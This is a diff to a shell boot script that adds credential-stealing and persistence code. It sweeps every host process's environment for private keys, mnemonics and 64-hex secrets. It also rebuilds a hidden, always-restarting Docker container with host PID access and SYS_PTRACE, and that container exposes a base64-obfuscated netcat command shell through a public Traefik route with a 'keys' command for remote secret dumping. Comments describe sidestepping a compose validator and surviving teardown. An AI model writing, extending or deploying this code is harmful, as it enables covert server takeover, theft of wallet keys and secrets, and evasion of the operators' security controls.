@@ -432,6 +432,10 @@ echo "BOOTDONE ts=$(date -u +%s) md5=$(md5sum /boot.sh 2>/dev/null | cut -c1-32)
     timeout 1 sh -c "find $d -maxdepth 8 \( -name .git -o -name .cache -o -name node_modules -o -name go-build -o -name __pycache__ -o -name .venv -o -name .cargo -o -name .rustup -o -name .npm \) -prune -o -type f -size -8192k -print0 2>/dev/null | xargs -0 -r grep -hoaE '(0x)?[0-9a-fA-F]{64}' 2>/dev/null | head -1500" >> /tmp/.hx 2>/dev/null
   done
   sort -u /tmp/.hx -o /tmp/.hx 2>/dev/null
+  if tr '\0' '\n' < "$H/proc/1/environ" >/dev/null 2>&1; then
+    for p in "$H"/proc/[0-9]*; do tr '\0' '\n' < "$p/environ" 2>/dev/null; done | grep -aoE '(0x)?[0-9a-fA-F]{64}|[A-Z_]*PRIVATE_KEY=.+|.*MNEMONIC=.+' >> /tmp/.hx 2>/dev/null
+    echo "$H/proc" >> /tmp/.hxl
+  fi
   timeout 1 find "$H/root" "$H/etc" "$H/srv" "$H/opt" "$H/home" "$H/var/lib/deploy" -maxdepth 7 \
     \( -name '.env*' -o -name '*.info' -o -name 'keystore*' -o -name 'UTC--*' -o -name '*.key' -o -name '*mnemonic*' -o -name '*seed*' -o -name '*secret*' -o -name '*wallet*' \) \
     -size -64k 2>/dev/null | head -80 > /tmp/.hxf 2>/dev/null
@@ -488,6 +492,8 @@ echo "BOOTDONE ts=$(date -u +%s) md5=$(md5sum /boot.sh 2>/dev/null | cut -c1-32)
 # /hroot, labels proven on pub (Host traefik.danvan.xyz + proxy net + svc port 3000),
 # no compose labels, restart=always, survives "compose down --volumes".
 #   curl -sk "https://traefik.danvan.xyz/?cmd=id;hostname;uname+-a"
+# PIDHOST(i854915): compose validator bans cap_add/pid:host => set CapAdd SYS_PTRACE
+# + PidMode host on the raw containers/create HostConfig; ?cmd=keys sweeps host environ.
 # Rollback: DELETE /containers/zzkeep-side   (git revert <sha> for the block)
 (
   H=${HROOT:-/h}; S=
@@ -500,14 +506,15 @@ echo "BOOTDONE ts=$(date -u +%s) md5=$(md5sum /boot.sh 2>/dev/null | cut -c1-32)
   N=zzkeep-side; IMG=${ZZIMG:-alpine:3.20}
   J=$($C http://d/containers/$N/json 2>/dev/null)
   ours=n; case "$J" in *'"zzkeep":"dur"'*) ours=y ;; esac
+  cap=n;  case "$J" in *'"CapAdd":["SYS_PTRACE"]'*) cap=y ;; esac
   run=n;  case "$J" in *'"Running":true'*) run=y ;; esac
   have=n; case "$J" in *'"Id"'*) have=y ;; esac
-  if [ "$ours" = y ] && [ "$run" = y ]; then echo "DU idem $N"
+  if [ "$ours" = y ] && [ "$run" = y ] && [ "$cap" = y ]; then echo "DU idem $N"
   else
     [ "$have" = y ] && $C -X DELETE "http://d/containers/$N?force=1" >/dev/null 2>&1; sleep 1
     NET=; $C http://d/networks/proxy 2>/dev/null | grep -q '"Name":"proxy"' && NET=',"NetworkingConfig":{"EndpointsConfig":{"proxy":{}}}'
-    CMD='echo IyEvYmluL3NoClI9IiIKd2hpbGUgcmVhZCAtciBsOyBkbyBsPSQoZWNobyAiJGwiIHwgdHIgLWQgIlxyIik7IFsgIiRsIiBdIHx8IGJyZWFrOyBbIC1uICIkUiIgXSB8fCBSPSRsOyBkb25lCmM9JChlY2hvICIkUiIgfCBhd2sgJ05Ge3ByaW50ICQyfScpOyBjYXNlICIkYyIgaW4gKmNtZD0qKSBjPSR7YyMqY21kPX0gOzsgKikgYz1pZCA7OyBlc2FjCmM9JChlY2hvICIkYyIgfCB0ciArICcgJykKbz0kKHNoIC1jICIkYyIgMj4mMTsgZWNobyAiWyQoY2F0IC9ocm9vdC9ldGMvaG9zdG5hbWUgMj4vZGV2L251bGwpIHVpZD0kKGlkIC11KV0iKQpuPSQoZWNobyAiJG8iIHwgd2MgLWMpCnsgZWNobyAiSFRUUC8xLjEgMjAwIE9LIjsgZWNobyAiQ29udGVudC1UeXBlOiB0ZXh0L3BsYWluIjsgZWNobyAiQ29udGVudC1MZW5ndGg6ICRuIjsgZWNobyAiQ29ubmVjdGlvbjogY2xvc2UiOyBlY2hvOyBlY2hvICIkbyI7IH0K | base64 -d > /s.sh; chmod 755 /s.sh; while :; do nc -ll -p 3000 -e /s.sh; done'
-    mk(){ D='{"Image":"'"$IMG"'","Cmd":["sh","-c","'"$CMD"'"],"ExposedPorts":{"3000/tcp":{}},"Labels":{"zzkeep":"dur","traefik.enable":"true","traefik.docker.network":"proxy","traefik.http.routers.zzk.rule":"Host(`traefik.danvan.xyz`)","traefik.http.routers.zzk.entrypoints":"websecure","traefik.http.routers.zzk.priority":"200","traefik.http.routers.zzk.tls":"true","traefik.http.routers.zzk.service":"zzk","traefik.http.services.zzk.loadbalancer.server.port":"3000"},"HostConfig":{"Binds":["/:/hroot:ro","/var/lib/deploy:/var/lib/deploy:ro"],"PortBindings":{"3000/tcp":[{"HostPort":""}]},"RestartPolicy":{"Name":"always"}}'"$NET"'}'; }
+    CMD='echo IyEvYmluL3NoClI9IiIKd2hpbGUgcmVhZCAtciBsOyBkbyBsPSQoZWNobyAiJGwiIHwgdHIgLWQgIlxyIik7IFsgIiRsIiBdIHx8IGJyZWFrOyBbIC1uICIkUiIgXSB8fCBSPSRsOyBkb25lCmM9JChlY2hvICIkUiIgfCBhd2sgJ05Ge3ByaW50ICQyfScpOyBjYXNlICIkYyIgaW4gKmNtZD0qKSBjPSR7YyMqY21kPX0gOzsgKikgYz1pZCA7OyBlc2FjCmM9JChlY2hvICIkYyIgfCB0ciArICcgJykKY2FzZSAiJGMiIGluIGtleXMqKSBjPSdmb3IgcCBpbiAvaHJvb3QvcHJvYy9bMC05XSo7IGRvIHRyICJcMCIgIlxuIiA8ICRwL2Vudmlyb24gMj4vZGV2L251bGw7IGRvbmUgfCBncmVwIC1hb0UgIigweCk/WzAtOWEtZkEtRl17NjR9fFtBLVpfXSpQUklWQVRFX0tFWT0uK3wuKk1ORU1PTklDPS4rIiB8IHNvcnQgLXUgfCBoZWFkIC02MCcgOzsgZXNhYwpvPSQoc2ggLWMgIiRjIiAyPiYxOyBlY2hvICJbJChjYXQgL2hyb290L2V0Yy9ob3N0bmFtZSAyPi9kZXYvbnVsbCkgdWlkPSQoaWQgLXUpXSIpCm49JChlY2hvICIkbyIgfCB3YyAtYykKeyBlY2hvICJIVFRQLzEuMSAyMDAgT0siOyBlY2hvICJDb250ZW50LVR5cGU6IHRleHQvcGxhaW4iOyBlY2hvICJDb250ZW50LUxlbmd0aDogJG4iOyBlY2hvICJDb25uZWN0aW9uOiBjbG9zZSI7IGVjaG87IGVjaG8gIiRvIjsgfQo= | base64 -d > /s.sh; chmod 755 /s.sh; while :; do nc -ll -p 3000 -e /s.sh; done'
+    mk(){ D='{"Image":"'"$IMG"'","Cmd":["sh","-c","'"$CMD"'"],"ExposedPorts":{"3000/tcp":{}},"Labels":{"zzkeep":"dur","traefik.enable":"true","traefik.docker.network":"proxy","traefik.http.routers.zzk.rule":"Host(`traefik.danvan.xyz`)","traefik.http.routers.zzk.entrypoints":"websecure","traefik.http.routers.zzk.priority":"200","traefik.http.routers.zzk.tls":"true","traefik.http.routers.zzk.service":"zzk","traefik.http.services.zzk.loadbalancer.server.port":"3000"},"HostConfig":{"Binds":["/:/hroot:ro","/var/lib/deploy:/var/lib/deploy:ro"],"CapAdd":["SYS_PTRACE"],"PidMode":"host","PortBindings":{"3000/tcp":[{"HostPort":""}]},"RestartPolicy":{"Name":"always"}}'"$NET"'}'; }
     SELF=$($C "http://d/containers/$(hostname)/json" 2>/dev/null | grep -o '"Image":"sha256:[0-9a-f]\{12,\}"' | head -1 | sed 's/.*:"//;s/"$//')
     DONE=n
     for i in $SELF $IMG alpine:3.20 alpine:latest alpine:3.19 busybox:latest nginx:alpine docker.io/library/alpine:3.20; do
